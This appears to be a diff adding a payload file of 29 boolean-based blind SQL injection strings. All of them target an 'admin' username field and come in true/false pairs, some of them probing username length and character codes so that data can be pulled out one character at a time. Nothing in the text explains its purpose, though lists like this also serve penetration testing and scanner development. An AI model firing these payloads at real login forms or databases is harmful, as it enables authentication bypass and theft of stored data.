@@ -1,0 +1,29 @@
+admin' AND 1=1-- 
+admin' AND 1=2-- 
+admin' AND 2=2-- 
+admin' AND 5>3-- 
+admin' AND 3<1-- 
+admin' OR 1=1-- 
+admin' OR 1=2-- 
+admin' AND 'a'='a'-- 
+admin' AND 'a'='b'-- 
+admin' AND LENGTH(username)>1-- 
+admin' AND LENGTH(username)<1-- 
+admin' AND ASCII(SUBSTRING(username,1,1))>64-- 
+admin' AND ASCII(SUBSTRING(username,1,1))<64-- 
+admin' AND 10=10-- 
+admin' AND 10=11-- 
+admin' AND 99=99-- 
+admin' AND 99=100-- 
+admin' AND 4!=5-- 
+admin' AND 4!=4-- 
+admin' AND 7>=7-- 
+admin' AND 7>=8-- 
+admin' AND 6<=6-- 
+admin' AND 6<=5-- 
+admin' AND (1=1)-- 
+admin' AND (1=2)-- 
+admin' AND (2>1)-- 
+admin' AND (1>2)-- 
+admin' AND 3 BETWEEN 1 AND 5-- 
+admin' AND 3 BETWEEN 6 AND 8-- 
